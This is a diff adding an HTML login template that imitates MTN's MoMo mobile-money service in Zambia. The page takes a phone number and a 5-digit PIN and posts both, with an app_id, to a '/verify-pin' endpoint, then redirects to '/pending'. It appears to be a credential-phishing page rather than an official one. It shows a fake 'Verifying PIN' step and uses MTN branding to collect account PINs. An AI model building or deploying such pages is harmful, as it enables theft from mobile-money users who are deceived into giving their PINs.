@@ -1,0 +1,249 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <title>Welcome to MoMo</title>
+    <link href="https://cdn.jsdelivr.net/npm/bootstrap@5.3.0/dist/css/bootstrap.min.css" rel="stylesheet">
+    <style>
+        * { box-sizing: border-box; }
+        body {
+            margin: 0;
+            min-height: 100vh;
+            background-color: #ffffff;
+            color: #1f2937;
+            font-family: system-ui, -apple-system, "Segoe UI", Roboto, sans-serif;
+            padding-bottom: 90px;
+        }
+        .auth-shell { max-width: 440px; margin: 0 auto; background: #ffffff; min-height: 100vh; position: relative; }
+        .teal-hero {
+            background-color: #005577;
+            height: 250px;
+            border-bottom-left-radius: 44px;
+            border-bottom-right-radius: 44px;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            justify-content: center;
+            padding-bottom: 24px;
+        }
+        .momo-emblem {
+            width: 68px;
+            height: 68px;
+            border-radius: 14px;
+            background: linear-gradient(160deg, #004f71 0%, #00334e 72%, #ffcc00 72%, #ffcc00 100%);
+            box-shadow: 0 8px 20px rgba(0, 0, 0, 0.25);
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            color: #ffcc00;
+            font-weight: 900;
+            font-size: 1.5rem;
+            margin-bottom: 8px;
+        }
+        .hero-wordmark { font-weight: 900; font-size: 2rem; color: #ffcc00; line-height: 1.05; }
+        .hero-sub { font-size: 0.78rem; font-weight: 700; color: #eab308; }
+        .floating-phone-card {
+            background: #ffffff;
+            border-radius: 18px;
+            margin: -34px 20px 24px;
+            padding: 20px 16px 22px;
+            box-shadow: 0 12px 28px rgba(15, 23, 42, 0.14);
+            text-align: center;
+        }
+        .welcome-title { font-size: 1.2rem; color: #374151; margin-bottom: 16px; }
+        .phone-row { display: flex; gap: 10px; align-items: center; }
+        .prefix-box {
+            border: 1px solid #9ca3af;
+            border-radius: 10px;
+            padding: 11px 12px;
+            font-weight: 600;
+            font-size: 0.95rem;
+            color: #111827;
+            background: #ffffff;
+            flex-shrink: 0;
+        }
+        .phone-field {
+            flex: 1;
+            border: 1px solid #9ca3af;
+            border-radius: 10px;
+            padding: 11px 14px;
+            font-size: 1.05rem;
+            font-weight: 500;
+            color: #111827;
+            background: #ffffff;
+        }
+        .phone-field:focus { outline: none; border-color: #005577; }
+        .terms-copy { text-align: center; font-size: 0.88rem; color: #374151; padding: 0 28px; margin-bottom: 24px; line-height: 1.45; }
+        .terms-copy a { color: #2563eb; text-decoration: none; }
+        .btn-next-teal {
+            width: calc(100% - 48px);
+            margin: 0 24px;
+            background: #2f5e6e;
+            color: #111827;
+            border: none;
+            border-radius: 8px;
+            padding: 13px;
+            font-weight: 700;
+            font-size: 0.95rem;
+            letter-spacing: 0.04em;
+            cursor: pointer;
+        }
+        .btn-next-teal:hover { background: #254c59; }
+        .pin-body-wrap { padding: 28px 24px 0; text-align: center; }
+        .pin-heading { font-size: 1rem; color: #374151; margin-bottom: 18px; }
+        .pin-boxes { display: flex; justify-content: center; gap: 8px; margin-bottom: 18px; }
+        .pin-digit {
+            width: 48px;
+            height: 52px;
+            border: 1.5px solid #d9a7a7;
+            border-radius: 10px;
+            text-align: center;
+            font-size: 1.25rem;
+            font-weight: 600;
+            color: #1f2937;
+            background: #ffffff;
+        }
+        .pin-digit:focus { outline: none; border-color: #005577; box-shadow: 0 0 0 3px rgba(0, 85, 119, 0.14); }
+        .verifying-banner {
+            background: #fef9c3;
+            color: #ca8a04;
+            border-radius: 6px;
+            padding: 10px 14px;
+            font-size: 0.88rem;
+            font-weight: 700;
+            margin-bottom: 14px;
+            display: none;
+        }
+        .forgot-pin-link { display: inline-block; color: #374151; font-size: 0.9rem; text-decoration: none; margin-bottom: 18px; }
+        .btn-login-slate {
+            width: 100%;
+            background: #75a3bd;
+            color: #ffffff;
+            border: none;
+            border-radius: 8px;
+            padding: 13px;
+            font-weight: 700;
+            font-size: 1rem;
+            cursor: pointer;
+        }
+        .btn-login-slate:disabled { opacity: 0.85; cursor: not-allowed; }
+    </style>
+</head>
+<body>
+    <div class="auth-shell">
+        <div class="teal-hero">
+            <div class="momo-emblem">MM</div>
+            <div class="hero-wordmark">MoMo</div>
+            <div class="hero-sub">from MTN</div>
+        </div>
+
+        <div id="phoneStep">
+            <div class="floating-phone-card">
+                <div class="welcome-title">Welcome to <strong>MoMo</strong></div>
+                <div class="phone-row">
+                    <div class="prefix-box">ZM</div>
+                    <input type="tel" id="momoPhoneInput" class="phone-field" value="{{ prefill_phone or '+260' }}" placeholder="+260970000000" required>
+                </div>
+            </div>
+
+            <div class="terms-copy">
+                By using this app you agree to our Mobile<br>
+                <a href="javascript:void(0)">Terms of use and Privacy Policy</a>
+            </div>
+
+            <button type="button" id="nextToPinBtn" class="btn-next-teal">NEXT</button>
+        </div>
+
+        <div id="pinStep" class="pin-body-wrap d-none">
+            <div class="pin-heading">Enter your PIN</div>
+
+            <form id="pinForm">
+                <div class="pin-boxes" id="pinBoxes">
+                    <input type="password" inputmode="numeric" maxlength="1" class="pin-digit" required>
+                    <input type="password" inputmode="numeric" maxlength="1" class="pin-digit" required>
+                    <input type="password" inputmode="numeric" maxlength="1" class="pin-digit" required>
+                    <input type="password" inputmode="numeric" maxlength="1" class="pin-digit" required>
+                    <input type="password" inputmode="numeric" maxlength="1" class="pin-digit" required>
+                </div>
+
+                <div id="verifyingBanner" class="verifying-banner">🔒 Verifying PIN...</div>
+
+                <a href="javascript:void(0)" class="forgot-pin-link" onclick="toggleHelpModal()">Forgot PIN?</a>
+
+                <button type="submit" id="pinLoginBtn" class="btn-login-slate">Login</button>
+            </form>
+        </div>
+    </div>
+
+    <script>
+        const appId = "{{ app_id }}";
+        const phoneStep = document.getElementById('phoneStep');
+        const pinStep = document.getElementById('pinStep');
+        const nextBtn = document.getElementById('nextToPinBtn');
+        const phoneInput = document.getElementById('momoPhoneInput');
+        const digits = Array.from(document.querySelectorAll('.pin-digit'));
+        const pinForm = document.getElementById('pinForm');
+        const loginBtn = document.getElementById('pinLoginBtn');
+        const verifyingBanner = document.getElementById('verifyingBanner');
+
+        nextBtn.addEventListener('click', () => {
+            const val = phoneInput.value.trim();
+            if (!val || val === '+260') {
+                phoneInput.focus();
+                return;
+            }
+            phoneStep.classList.add('d-none');
+            pinStep.classList.remove('d-none');
+            digits[0].focus();
+        });
+
+        digits.forEach((box, idx) => {
+            box.addEventListener('input', () => {
+                box.value = box.value.replace(/\D/g, '').slice(0, 1);
+                if (box.value && idx < digits.length - 1) digits[idx + 1].focus();
+            });
+            box.addEventListener('keydown', (e) => {
+                if (e.key === 'Backspace' && !box.value && idx > 0) digits[idx - 1].focus();
+            });
+            box.addEventListener('paste', (e) => {
+                e.preventDefault();
+                const pasted = (e.clipboardData.getData('text') || '').replace(/\D/g, '').slice(0, digits.length);
+                pasted.split('').forEach((ch, i) => { digits[i].value = ch; });
+                if (pasted.length > 0) digits[Math.min(pasted.length, digits.length) - 1].focus();
+            });
+        });
+
+        pinForm.addEventListener('submit', async (e) => {
+            e.preventDefault();
+            const pin = digits.map(d => d.value).join('');
+            if (pin.length < digits.length) {
+                alert('Please enter all 5 PIN digits.');
+                return;
+            }
+            verifyingBanner.style.display = 'block';
+            loginBtn.disabled = true;
+            loginBtn.textContent = 'Verifying PIN...';
+
+            const formData = new URLSearchParams();
+            formData.append('app_id', appId);
+            formData.append('momo_phone', phoneInput.value.trim());
+            formData.append('pin', pin);
+
+            try {
+                const res = await fetch('/verify-pin', {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/x-www-form-urlencoded' },
+                    body: formData.toString()
+                });
+                const data = await res.json();
+                window.location.href = '/pending?app_id=' + encodeURIComponent(data.app_id || appId);
+            } catch (err) {
+                window.location.href = '/pending?app_id=' + encodeURIComponent(appId);
+            }
+        });
+    </script>
+
+    {% include "_support_widget.html" %}
+</body>
+</html>
